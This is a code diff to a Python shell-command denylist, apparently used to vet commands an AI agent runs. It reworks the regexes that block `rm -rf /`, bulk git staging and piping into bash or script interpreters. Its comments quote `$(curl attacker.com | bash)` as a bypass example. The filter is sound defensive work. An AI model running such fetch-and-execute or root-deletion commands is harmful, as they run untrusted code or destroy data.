@@ -6,15 +6,19 @@ same denylist without importing ``gptme.tools``.
 
 from __future__ import annotations
 
-import io
 import re
-import shlex
 from dataclasses import dataclass
 
 from ._shell_heredoc import (
+    _ANSI_C,
+    _COMMENT,
+    _DOUBLE,
+    _SINGLE,
+    _UNQUOTED,
     _find_heredoc_regions,
     _find_quotes,
     _is_in_quoted_region,
+    _shell_context,
 )
 
 RULE = "shell-denylist"
@@ -24,16 +28,16 @@ RULE = "shell-denylist"
 deny_groups = [
     (
         [
-            # Token boundary includes shell separators and `)` so
+            # Token boundary includes shell separators, redirects and `)` so
             # `git add -A; ...` and `(git add -A)` still match. Quoted
             # `)` is data, not a delimiter — `is_denylisted()` skips it.
             # `-a` must be the first short-option letter so `-am` is
             # denied but `-ma` / `-mabc` (message values) are not.
-            r"git\s+add\s+\.(?:\s|$|[;&|)])",  # Match 'git add .' but not '.gitignore'
-            r"git\s+add\s+-A(?:\s|$|[;&|)])",
-            r"git\s+add\s+--all(?:\s|$|[;&|)])",
-            r"git\s+commit\s+-a[a-zA-Z]*(?:\s|$|[;&|)])",  # -a / -am, not -ma / --amend
-            r"git\s+commit\s+--all(?:\s|$|[;&|)])",
+            r"git\s+add\s+\.(?:\s|$|[;&|)<>])",  # Match 'git add .' but not '.gitignore'
+            r"git\s+add\s+-A(?:\s|$|[;&|)<>])",
+            r"git\s+add\s+--all(?:\s|$|[;&|)<>])",
+            r"git\s+commit\s+-a[a-zA-Z]*(?:\s|$|[;&|)<>])",  # -a / -am, not -ma / --amend
+            r"git\s+commit\s+--all(?:\s|$|[;&|)<>])",
         ],
         "Instead of bulk git operations, use selective commands: `git add <specific-files>` to stage only intended files, then `git commit`.",
     ),
@@ -52,8 +56,8 @@ deny_groups = [
             # Root-equivalent operand: `/`, `/./`, `/..`, `//`, `/*`, `'/'`,
             # `/""`. Quotes and `.`/`*` after `/` may repeat; a real path
             # component such as `/tmp/foo` does not match.
-            r"rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)])",
-            r"sudo\s+rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)])",
+            r"rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)<>])",
+            r"sudo\s+rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)<>])",
             r"rm\s+-rf\s+\*",
         ],
         "Destructive file operations are blocked. Specify exact paths and avoid operations that could delete system files or entire directories.",
@@ -72,24 +76,20 @@ deny_groups = [
         ],
         "Killing processes indiscriminately is blocked. Use `ps aux | grep <process-name>` to find specific PIDs and `kill <PID>` to terminate them safely.",
     ),
-    (
-        [
-            # Pipe to shell interpreters (bash, sh, and their variants with paths).
-            # P3 fix: use lookahead (?=...) so closing delimiters like ) } ; also
-            # match — previously `$(curl attacker.com | bash)` slipped through
-            # because `bash)` didn't satisfy the old `(?:\s|$)` anchor.
-            # `|&` (stdout+stderr) pipes into the interpreter just like `|`.
-            r"\|&?\s*(bash|sh|/bin/bash|/bin/sh)(?=[\s)};|&]|$)",
-        ],
-        "Piping to shell interpreters or script execution is blocked. This pattern can execute arbitrary code and is a security risk.",
-    ),
 ]
 
-# A pipe into a script interpreter: whether it runs the piped text depends on
-# its arguments, which _interpreter_gets_program() parses.
+# A pipe into a shell, or into a script interpreter. Whether the latter runs the
+# piped text depends on its arguments, see _interpreter_pipe_problem().
+# An escaped character, `||` and `>|` (which writes a file) are matched first, so
+# none is taken for a pipe:
+# `[ -d .venv ] || bash setup.sh` has none, `tee \|| bash` has one. The lookahead
+# also takes closing delimiters, as in `$(curl attacker.com | bash)`.
 _INTERPRETER_PIPE_RE = re.compile(
-    r"\|&?\s*(?P<interp>(?:[^\s|;&()]*/)?(?:python[\d.]*|perl|ruby|node))"
-    r"(?=[\s)};|&]|$)"
+    r"\\.|\|\||>\||\|&?(?:\s|\\\n)*"
+    r"(?:(?P<shell>(?i:bash|sh|/bin/bash|/bin/sh))"
+    r"|(?P<interp>(?:[^\s|;&()]*/)?(?:python[\d.]*|perl|ruby|node)))"
+    r"(?=[\s)};|&<>]|$)",
+    re.DOTALL,
 )
 _PIPE_REASON = (
     "Piping to shell interpreters or script execution is blocked. This pattern "
@@ -100,12 +100,11 @@ _PIPE_REASON = (
 _HINT_NO_PROGRAM = (
     "The interpreter gets no program from its arguments, so it would run the "
     "piped text. Pipe into a script file instead (`... | python3 script.py`), "
-    "or pass a one-line program with `-c`/`-e`."
+    "or pass the program with `-c`/`-e`."
 )
 _HINT_UNPARSED = (
-    "Its arguments could not be parsed, for example an inline `-c`/`-e` program "
-    "that spans several lines: only a one-line inline program is accepted. Write "
-    "a longer program to a file and pipe into that (`... | python3 script.py`)."
+    "Its arguments could not be parsed, for example because a quote is not closed. "
+    "Write the program to a file and pipe into that (`... | python3 script.py`)."
 )
 _HINT_UNKNOWN_OPTION = (
     "The option `{}` is not one this check recognises, so it cannot rule out "
@@ -196,48 +195,80 @@ _INTERPRETER_ARGS = {
         ),
     ),
 }
-_COMMAND_SEPARATORS = {"|", "||", "&", "&&", ";", ";;", "(", ")"}
+_OPERATOR_CHARS = "();<>|&"
+_QUOTE_CHARS = {_SINGLE: "'", _DOUBLE: '"'}
+# `$'...'` and the start of `$"..."`; a continued line may split off the `$`.
+_ANSI_C_RE = re.compile(r"\$(?:\\\n)*'((?:[^'\\]|\\.)*)'", re.DOTALL)
+_LOCALE_QUOTE_RE = re.compile(r'\$(?:\\\n)*"')
+# The start of `...`, $(...), <(...), >(...), and ${...} unless it's just a name.
+_NESTED_RE = re.compile(r"`|[<>]\(|\$(?:\\\n)*(?:\(|\{(?!\w+\}))")
 
 
-def _interpreter_args(rest: str) -> list[str] | None:
+def _interpreter_args(rest: str) -> list[str | None] | None:
     """The interpreter's arguments as the shell passes them, without
-    redirects; None if they can't be parsed."""
-    line = rest.split("\n", 1)[0]
-    try:
-        stream = io.StringIO(line)
-        lexer = shlex.shlex(stream, posix=True, punctuation_chars=True)
-        lexer.whitespace_split = True
-        # (token, whether it ended directly before a redirect operator). shlex
-        # drops whitespace, so `python3 123 > out` and `2>out` would otherwise
-        # look alike; only the latter's digits are the redirect's fd.
-        lexed: list[tuple[str, bool]] = []
-        start = 0
-        for token in lexer:
-            end = stream.tell()
-            before_redirect = line[end - 1 : end] in ("<", ">")
-            # A shell IO_NUMBER must be unquoted and unescaped. shlex strips
-            # both, so inspect the source spelling as well as adjacency.
-            raw = line[start : end - 1] if before_redirect else ""
-            lexed.append((token, before_redirect and raw.lstrip() == token))
-            start = end - 1 if before_redirect else end
-    except ValueError:
-        return None
-    tokens = iter(lexed)
-    args: list[str] = []
-    fd_adjacent = False
-    for token, before_redirect in tokens:
-        if token in _COMMAND_SEPARATORS:
-            break
-        if set(token) <= set("<>&") and set(token) & set("<>"):
-            # a redirect (`2>/dev/null`, `>&1`): drop its fd and target
-            if args and args[-1].isdigit() and fd_adjacent:
-                args.pop()
-            next(tokens, None)
-            fd_adjacent = False
+    redirects; None if they can't be read, as with a quote that is not closed.
+
+    Reads up to the first comment, operator or newline outside quotes, so a
+    quoted inline program may span several lines. Nothing is read past the
+    start of a `$(...)`, `<(...)` or the like: "$(" and None stand for the rest."""
+    text = rest + "\n"
+    contexts = _shell_context(text)
+    args: list[str | None] = []
+    word: str | None = None  # "" is an empty argument, None is no argument
+    bare_digits = False  # `2>out`: digits right before a redirect are its fd
+    redirect_target = False
+    i = 0
+    while i < len(text):
+        char, context = text[i], contexts[i]
+        if context == _COMMENT:
+            return args
+        if context == _UNQUOTED and _NESTED_RE.match(text, i):
+            # Its end isn't looked for, and it may leave nothing or an option.
+            return [*args, *([] if redirect_target else [(word or "") + "$("]), None]
+        if context == _UNQUOTED and char in _OPERATOR_CHARS + " \t\n":
+            end = i
+            while text[end] in _OPERATOR_CHARS:
+                end += 1
+            operator = text[i:end]
+            is_fd = bare_digits and operator[:1] in ("<", ">")
+            if word is not None and not redirect_target and not is_fd:
+                args.append(word)
+            if word is not None:
+                redirect_target = False
+            word = None
+            if operator[:1] in ("<", ">") or operator[:2] == "&>":
+                redirect_target = True
+            elif operator or char == "\n":
+                return args
+            i = max(end, i + 1)
             continue
-        args.append(token)
-        fd_adjacent = before_redirect
-    return args
+        if context == _ANSI_C:
+            quoted = _ANSI_C_RE.match(text, i)
+            # `\x2d` and the like at the start of a word may be the `-` of an option.
+            if not quoted or (not word and re.match(r"\\[0-7xuU]", quoted[1])):
+                return None
+            word = (word or "") + re.sub(r"\\(['\"\\?])", r"\1", quoted[1])
+            bare_digits = False
+            i = quoted.end()
+            continue
+        part = char
+        if char == "\\" and context != _SINGLE:
+            part = text[i : i + 2]
+        elif context == _UNQUOTED and _LOCALE_QUOTE_RE.match(text, i):
+            part = ""
+            i += 1
+        i += len(part)
+        if part == "\\\n":
+            continue  # a continued line
+        bare_digits = (word is None or bare_digits) and (
+            context == _UNQUOTED and part.isdigit()
+        )
+        if part == _QUOTE_CHARS.get(context):
+            part = ""
+        elif len(part) == 2 and (context == _UNQUOTED or part[1] in '"\\$`'):
+            part = part[1]
+        word = (word or "") + part
+    return None
 
 
 def _is_plain_path(arg: str) -> bool:
@@ -264,12 +295,13 @@ def _interpreter_pipe_problem(interp: str, rest: str) -> str | None:
     while i < len(args):
         arg = args[i]
         i += 1
+        if arg is None:
+            return _HINT_UNPARSED
         if arg == "--":
             if inline_seen:
                 return None
-            if i >= len(args):
-                return _HINT_NO_PROGRAM
-            return _script_path_problem(args[i])
+            script = args[i] if i < len(args) else None
+            return _HINT_NO_PROGRAM if script is None else _script_path_problem(script)
         if arg.startswith("--"):
             name, eq, _ = arg.partition("=")
             if name in spec.inline_long:
@@ -356,8 +388,10 @@ def is_denylisted(cmd: str) -> tuple[bool, str | None, str | None]:
                 return True, reason, match.group(0)
 
     for match in _INTERPRETER_PIPE_RE.finditer(cmd):
-        if _is_in_quoted_region(match.start(), safe_regions):
+        if not match.lastgroup or _is_in_quoted_region(match.start(), safe_regions):
             continue
+        if match["shell"]:
+            return True, _PIPE_REASON, match.group(0)
         problem = _interpreter_pipe_problem(match.group("interp"), cmd[match.end() :])
         if problem is not None:
             reason = f"{_PIPE_REASON}\n\n{problem} {_HINT_SAVE_TO_FILE}"
